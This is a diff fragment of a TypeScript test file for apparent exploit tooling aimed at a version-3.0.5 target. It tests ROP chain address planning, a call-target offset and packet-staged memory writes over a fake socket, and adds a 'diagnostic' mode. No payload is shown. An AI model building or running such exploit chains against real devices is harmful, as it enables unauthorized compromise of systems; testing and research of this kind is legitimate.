     /expects scratch main\+0x129b000/
+  );
+  assert.throws(
+    () => buildV305BridgePlan("x", MAIN_BASE, V305_PROFILE, { mode: "bogus" as never }),
+    /Unknown v3\.0\.5 thread bridge mode/
   );
 });
 
@@ -261,7 +373,7 @@ test("sendV305ThreadBridgePackets sends one 100 ms-gapped V3-A packet per qword 
   const options = makeTestOptions(["--text", "Thread OK"]);
   const socket = new FakeSocket();
   const delays: number[] = [];
-  const plan = buildV305BridgePlan(options.text, MAIN_BASE, V305_PROFILE);
+  const plan = buildV305BridgePlan(options.text, MAIN_BASE, V305_PROFILE, { mode: "diagnostic" });
   const summary = await sendV305ThreadBridgePackets(
     options,
     V305_PROFILE,
@@ -271,10 +383,12 @@ test("sendV305ThreadBridgePackets sends one 100 ms-gapped V3-A packet per qword 
     "[5/6]",
     async (ms) => {
       delays.push(ms);
-    }
+    },
+    "diagnostic"
   );
 
   assert.equal(socket.sent.length, plan.totalPackets);
+  assert.equal(summary.mode, "diagnostic");
   assert.equal(summary.packetsSent, plan.totalPackets);
   assert.equal(summary.stagingPackets, plan.writes.length);
   assert.equal(summary.callTarget, MAIN_BASE + 0x573a90n);
@@ -290,7 +404,8 @@ test("sendV305ThreadBridgePackets sends one 100 ms-gapped V3-A packet per qword 
   assert.equal(summary.loopContextAbs, plan.loopContextAbs);
   assert.equal(summary.fsPathAbs, plan.fsPathAbs);
   assert.equal(summary.fsOutAbs, plan.fsOutAbs);
-  assert.equal(summary.smokeRopAbs, plan.smokeRopAbs);
+  assert.equal(summary.rop0Abs, plan.rop0Abs);
+  assert.equal(summary.rop1Abs, plan.rop1Abs);
   assert.equal(summary.loopRopAbs, plan.loopRopAbs);
   assert.equal(summary.getEntryTypeAbs, plan.getEntryTypeAbs);
   assert.deepEqual(
@@ -298,7 +413,6 @@ test("sendV305ThreadBridgePackets sends one 100 ms-gapped V3-A packet per qword 
     plan.writes.map((write) => write.layoutOffset)
   );
 
-  // One 100 ms gap per staging write, then options.waitMs after the launch packet.
   assert.equal(delays.length, plan.writes.length + 1);
   for (let i = 0; i < plan.writes.length; i += 1) {
     assert.equal(delays[i], 100);
@@ -350,14 +464,14 @@ test("runExploitAuto v3 hook can replace the display stage with the thread bridg
     delay: (async (ms) => {
       delays.push(ms);
     }) as AutoDeps["delay"],
-    sendV3Display: sendV305ThreadBridgePackets,
+    sendV3Display: (o, p, s, m, l, st, d) => sendV305ThreadBridgePackets(o, p, s, m, l, st, d, "diagnostic"),
     v3DisplayDescription: "test bridge stage",
     v3DoneDescription: "test bridge done",
     enforceDisplayProfile: (profile) => {
       assert.equal(profile.id, "3.0.5");
     }
   };
-  const plan = buildV305BridgePlan(options.text, MAIN_BASE, V305_PROFILE);
+  const plan = buildV305BridgePlan(options.text, MAIN_BASE, V305_PROFILE, { mode: "diagnostic" });
   const result = await runExploitAuto(options, LOGGER, deps);
   assert.equal(result.profileId, "3.0.5");
   assert.equal(result.family, "v3");
